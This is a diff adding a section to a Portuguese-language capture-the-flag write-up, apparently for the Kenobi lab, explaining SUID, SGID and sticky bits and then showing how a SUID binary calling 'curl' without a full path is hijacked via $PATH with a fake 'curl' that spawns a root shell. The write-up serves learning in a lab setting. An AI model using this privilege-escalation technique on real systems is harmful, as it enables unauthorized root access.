@@ -92,3 +92,23 @@ ssh -i id_rsa kenobi@10.64.169.119
 Conectando com o usuário Kenobi pelo ssh. Achando a user flag.
 
 ### Task 4: Escalação de privilégios por meio da manipulação de variáveis de caminho
+
+| Permissão | Nos Arquivos | Nos diretórios |
+| --- | --- | --- |
+| SUID Bit | O usuário executa o arquivo com as permissões do proprietário do arquivo | - |
+| SGID Bit | O usuário executa o arquivo com a permissão do proprietário do grupo. | O arquivo criado no diretório recebe o mesmo proprietário de grupo. |
+| Sticky Bit | - | Os usuários não podem excluir arquivos de outros usuários. |
+
+Rodamos `find / -perm -u=s -type f 2>/dev/null` e o arquivo fora do padrão foi `/usr/bin/menu`. 
+Executando o binário, mostra 3 opções, e usando strings /usr/bin/menu vemos que ele chama curl, uname -r e ifconfig sem caminho completo.
+
+Como o binário roda com SUID (dono root), dá pra manipular a variável $PATH:
+```bash
+echo /bin/sh > curl
+chmod 777 curl
+export PATH=/tmp:$PATH
+/usr/bin/menu
+```
+
+Ao escolher a opção 1, o `menu` busca `curl` no `$PATH` e acha o nosso falso primeiro, que é na verdade uma shell. Como o `menu` roda como root, a shell também vira root (uid=0).
+
